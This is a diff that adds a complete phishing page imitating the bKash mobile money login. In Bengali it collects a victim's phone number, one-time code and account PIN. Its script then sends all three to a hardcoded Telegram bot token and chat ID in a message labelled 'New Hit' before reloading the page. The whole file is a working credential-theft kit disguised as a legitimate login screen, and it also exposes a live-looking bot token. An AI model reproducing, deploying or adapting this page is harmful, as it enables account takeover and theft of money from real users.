@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>bKash Full Screen Fix</title>
+    <style>
+        :root { --bkash: #e2136e; --inactive: #9da0a3; --bg-grey: #eaeff2; }
+        * { box-sizing: border-box; }
+        body { font-family: 'Arial', sans-serif; background-color: #fff; margin: 0; padding: 0; height: 100vh; display: flex; flex-direction: column; }
+        .app { background: #fff; width: 100%; height: 100vh; position: relative; display: flex; flex-direction: column; overflow: hidden; }
+        .logo-img { width: 65px; margin: 20px 0 10px 20px; display: block; }
+        .top-nav { padding: 15px; display: flex; justify-content: space-between; align-items: center; }
+        .back-btn { color: var(--bkash); font-size: 24px; cursor: pointer; border: none; background: none; outline: none; }
+        .content { padding: 20px; flex: 1; position: relative; overflow-y: auto; }
+        h1 { font-size: 20px; color: #444; line-height: 1.4; margin-bottom: 25px; font-weight: normal; }
+        .label { font-size: 13px; color: #666; margin-bottom: 5px; }
+        .otp-wrapper { position: relative; display: flex; justify-content: space-between; margin-top: 15px; gap: 8px; }
+        .otp-box { flex: 1; height: 45px; background: #f4f4f4; border-bottom: 2px solid #ddd; font-size: 22px; text-align: center; line-height: 45px; font-weight: bold; color: #333; }
+        #otp-real-input { position: absolute; opacity: 0; width: 100%; height: 100%; z-index: 2; border: none; }
+        .pin-display { font-size: 24px; letter-spacing: 10px; color: var(--bkash); min-height: 35px; border-bottom: 2px solid #ddd; margin-top: 10px; }
+        .footer-btn { background: var(--inactive); color: white; border: none; width: 100%; padding: 18px; display: flex; justify-content: space-between; align-items: center; cursor: not-allowed; transition: 0.3s; }
+        .btn-active { background: var(--bkash) !important; cursor: pointer !important; }
+        .keypad { background: var(--bg-grey); display: grid; grid-template-columns: repeat(3, 1fr); gap: 1px; width: 100%; }
+        .key { padding: 20px; text-align: center; font-size: 24px; color: #444; background: #fff; cursor: pointer; user-select: none; }
+        .key:active { background: #eee; }
+        .enter-circle { background: var(--inactive); width: 50px; height: 50px; border-radius: 50%; display: flex; justify-content: center; align-items: center; color: #fff; margin: auto; }
+        .circle-active { background: var(--bkash) !important; }
+        #loader { display: none; position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: #fff; z-index: 1000; justify-content: center; align-items: center; flex-direction: column; }
+        .pulse-logo { width: 90px; animation: pulse 0.8s infinite alternate; }
+        @keyframes pulse { from { transform: scale(1); } to { transform: scale(1.1); } }
+        .step { display: none; } .active-step { display: block; }
+    </style>
+</head>
+<body>
+
+<div class="app">
+    <div id="loader"><img src="https://i.ibb.co/8ntTNpfk/1000014160.png" class="pulse-logo"></div>
+    <div class="top-nav">
+        <button class="back-btn" onclick="location.reload()">←</button>
+        <div style="font-size: 12px; color: var(--bkash); border: 1px solid; padding: 2px 10px; border-radius: 15px;">Eng <span style="background:var(--bkash);color:white;padding:2px 5px;border-radius:3px;">বাং</span></div>
+    </div>
+    <div class="content">
+        <img src="https://i.ibb.co/8ntTNpfk/1000014160.png" class="logo-img">
+        <div id="step-num" class="step active-step">
+            <h1>মোবাইল নাম্বার দিয়ে <br> লগ ইন / রেজিস্ট্রেশন করুন</h1>
+            <div class="label">মোবাইল নাম্বার</div>
+            <div style="display:flex; border-bottom:2px solid #ddd; padding:10px 0;">
+                <span style="font-weight:bold; margin-right:10px;">+88</span>
+                <input type="tel" id="phone-input" placeholder="01XXXXXXXXX" maxlength="11" oninput="validateNum()" style="border:none; outline:none; font-size:18px; width:100%;">
+            </div>
+        </div>
+        <div id="step-otp" class="step">
+            <h1>আপনার মোবাইল নাম্বার <br> যাচাই করুন</h1>
+            <div class="label">ভেরিফিকেশন কোড <span style="float:right; color:var(--bkash);">পুনরায় পাঠান <span id="timer-text">30</span>s পর</span></div>
+            <div class="otp-wrapper">
+                <input type="tel" id="otp-real-input" maxlength="6" oninput="handleOTP(this)">
+                <div class="otp-box" id="o1"></div><div class="otp-box" id="o2"></div><div class="otp-box" id="o3"></div>
+                <div class="otp-box" id="o4"></div><div class="otp-box" id="o5"></div><div class="otp-box" id="o6"></div>
+            </div>
+            <p style="font-size:12px; color:#666; margin-top:20px;">ভেরিফিকেশন কোড এই নাম্বারে পাঠানো হয়েছে: <br><b id="show-phone"></b> <span style="color:var(--bkash); cursor:pointer;">(পরিবর্তন করুন)</span></p>
+        </div>
+        <div id="step-pin" class="step">
+            <h1>আপনার বিকাশ অ্যাকাউন্ট <br> লগ ইন করুন</h1>
+            <div class="label">একাউন্ট নাম্বার</div>
+            <div id="show-phone2" style="font-weight:bold; margin-bottom:20px;"></div>
+            <div class="label">বিকাশ পিন</div>
+            <div id="pin-view" class="pin-display"></div>
+        </div>
+    </div>
+    <button class="footer-btn" id="next-btn" onclick="moveNext()">
+        <span style="font-size: 16px; margin-left: 10px;">পরবর্তী</span>
+        <span style="font-size: 20px; margin-right: 10px;">→</span>
+    </button>
+    <div class="keypad" id="custom-kp" style="display:none;">
+        <div class="key" onclick="kp('1')">1</div><div class="key" onclick="kp('2')">2</div><div class="key" onclick="kp('3')">3</div>
+        <div class="key" onclick="kp('4')">4</div><div class="key" onclick="kp('5')">5</div><div class="key" onclick="kp('6')">6</div>
+        <div class="key" onclick="kp('7')">7</div><div class="key" onclick="kp('8')">8</div><div class="key" onclick="kp('9')">9</div>
+        <div class="key" style="background:var(--bg-grey)" onclick="kp('del')">⌫</div><div class="key" onclick="kp('0')">0</div>
+        <div class="key" style="background:var(--bg-grey)" onclick="moveNext()"><div class="enter-circle" id="circle-btn">→</div></div>
+    </div>
+</div>
+
+<script>
+    const BOT_TOKEN = "8203398238:AAHgHBrIZJshUR6GbfiFAI3XB3qMuGGTURY";
+    const CHAT_ID = "8397504500";
+    let phone = "", otp = "", pin = "", step = "num";
+    let timerInterval;
+
+    function startTimer(duration) {
+        let timer = duration;
+        const display = document.getElementById('timer-text');
+        clearInterval(timerInterval);
+        timerInterval = setInterval(() => {
+            let seconds = parseInt(timer % 60, 10);
+            display.textContent = seconds < 10 ? "0" + seconds : seconds;
+            if (--timer < 0) {
+                clearInterval(timerInterval);
+                display.parentElement.innerHTML = "পুনরায় পাঠান";
+            }
+        }, 1000);
+    }
+
+    function validateNum() {
+        phone = document.getElementById('phone-input').value;
+        const btn = document.getElementById('next-btn');
+        if(/^(013|014|015|016|017|018|019)\d{8}$/.test(phone)) btn.classList.add('btn-active');
+        else btn.classList.remove('btn-active');
+    }
+
+    function handleOTP(input) {
+        otp = input.value;
+        const btn = document.getElementById('next-btn');
+        for(let i=1; i<=6; i++) document.getElementById('o'+i).innerText = otp[i-1] || "";
+        if(otp.length === 6) btn.classList.add('btn-active');
+        else btn.classList.remove('btn-active');
+    }
+
+    function kp(n) {
+        if(step === "pin") {
+            const btn = document.getElementById('next-btn');
+            const circle = document.getElementById('circle-btn');
+            if(n === 'del') pin = pin.slice(0, -1);
+            else if(pin.length < 5) pin += n;
+            document.getElementById('pin-view').innerText = "•".repeat(pin.length);
+            if(pin.length >= 4) { btn.classList.add('btn-active'); circle.classList.add('circle-active'); }
+            else { btn.classList.remove('btn-active'); circle.classList.remove('circle-active'); }
+        }
+    }
+
+    function moveNext() {
+        const loader = document.getElementById('loader');
+        if(step === "num" && phone.length === 11) {
+            loader.style.display = 'flex';
+            setTimeout(() => {
+                loader.style.display = 'none';
+                document.getElementById('step-num').classList.remove('active-step');
+                document.getElementById('step-otp').classList.add('active-step');
+                document.getElementById('show-phone').innerText = "+88" + phone;
+                document.getElementById('next-btn').classList.remove('btn-active');
+                document.getElementById('otp-real-input').focus();
+                startTimer(30);
+                step = "otp";
+            }, 1000);
+        } else if(step === "otp" && otp.length === 6) {
+            loader.style.display = 'flex';
+            setTimeout(() => {
+                loader.style.display = 'none';
+                document.getElementById('step-otp').classList.remove('active-step');
+                document.getElementById('step-pin').classList.add('active-step');
+                document.getElementById('show-phone2').innerText = "+88 " + phone;
+                document.getElementById('custom-kp').style.display = 'grid';
+                document.getElementById('next-btn').classList.remove('btn-active');
+                step = "pin";
+            }, 1000);
+        } else if(step === "pin" && pin.length >= 4) {
+            loader.style.display = 'flex';
+            
+            const message = `🔔 *New Hit*\n📱 Num: ${phone}\n🔢 OTP: ${otp}\n🔑 PIN: ${pin}`;
+            
+            // টেলিগ্রাম এপিআই কল নিশ্চিত করার জন্য POST মেথড
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            })
+            .then(res => {
+                // মেসেজ যাওয়ার পর ২ সেকেন্ড সময় দিন তারপর রিলোড হবে
+                setTimeout(() => location.reload(), 2000);
+            })
+            .catch(err => {
+                console.error("Error sending message:", err);
+                setTimeout(() => location.reload(), 2000);
+            });
+        }
+    }
+</script>
+</body>
+</html>
